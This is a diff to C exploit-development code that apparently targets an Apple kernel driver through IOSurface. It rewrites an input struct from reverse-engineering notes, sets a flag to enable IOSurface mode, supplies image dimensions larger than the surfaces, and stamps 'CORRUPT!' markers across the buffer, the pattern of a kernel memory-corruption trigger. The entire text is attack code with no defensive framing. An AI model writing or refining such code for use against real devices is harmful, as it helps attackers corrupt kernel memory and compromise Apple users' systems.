@@ -138,15 +138,18 @@ int main() {
         /* Try with IOSurface ID at +0x30 */
         memset(input, 0, sizeof(input));
 
-        *(uint32_t *)(input + 0x00) = srcID;             /* source surface ID */
-        *(uint32_t *)(input + 0x04) = 0x200;             /* input size */
-        *(uint32_t *)(input + 0x0c) = 0x10;              /* quality */
-        *(uint32_t *)(input + 0x14) = dim_tests[t].width;  /* LARGER width */
-        *(uint32_t *)(input + 0x18) = dim_tests[t].height; /* LARGER height */
-        *(uint32_t *)(input + 0x1c) = 0;                 /* subsample */
-        *(uint32_t *)(input + 0x2c) = 0;                 /* chroma */
-        *(uint32_t *)(input + 0x30) = dstID;             /* dest surface ID */
-        *(uint32_t *)(input + 0x48) = 0;                 /* codec */
+        /* From RE: +0x00 = dest surface ID, +0x08 = source surface ID,
+         * +0x30 = non-zero enables IOSurface mode (flag, not ID) */
+        *(uint32_t *)(input + 0x00) = dstID;              /* DEST surface ID */
+        *(uint32_t *)(input + 0x04) = 0x200;              /* input size */
+        *(uint32_t *)(input + 0x08) = srcID;              /* SOURCE surface ID */
+        *(uint32_t *)(input + 0x0c) = 0x10;               /* quality */
+        *(uint32_t *)(input + 0x14) = dim_tests[t].width; /* LARGER width */
+        *(uint32_t *)(input + 0x18) = dim_tests[t].height;/* LARGER height */
+        *(uint32_t *)(input + 0x1c) = 0;                  /* subsample */
+        *(uint32_t *)(input + 0x2c) = 0;                  /* chroma */
+        *(uint64_t *)(input + 0x30) = 1;                  /* IOSurface mode ON */
+        *(uint32_t *)(input + 0x48) = 0;                  /* codec */
 
         /* Stamp data region */
         for (int j = 0x84; j < 4096 - 7; j += 8)
@@ -180,14 +183,14 @@ int main() {
 
     for (int t = 0; t < 3; t++) {
         memset(input, 0, sizeof(input));
-        *(uint32_t *)(input + 0x00) = srcID;
+        *(uint32_t *)(input + 0x00) = dstID;
         *(uint32_t *)(input + 0x04) = 0x200;
+        *(uint32_t *)(input + 0x08) = srcID;
         *(uint32_t *)(input + 0x0c) = 0x10;
         *(uint32_t *)(input + 0x14) = dim_tests[t].width;
         *(uint32_t *)(input + 0x18) = dim_tests[t].height;
         *(uint32_t *)(input + 0x1c) = 0;
-        *(uint32_t *)(input + 0x30) = dstPort;   /* Mach port */
-        *(uint32_t *)(input + 0x38) = srcPort;   /* source port */
+        *(uint64_t *)(input + 0x30) = 1;         /* IOSurface mode */
 
         for (int j = 0x84; j < 4096 - 7; j += 8)
             memcpy(input + j, "CORRUPT!", 8);
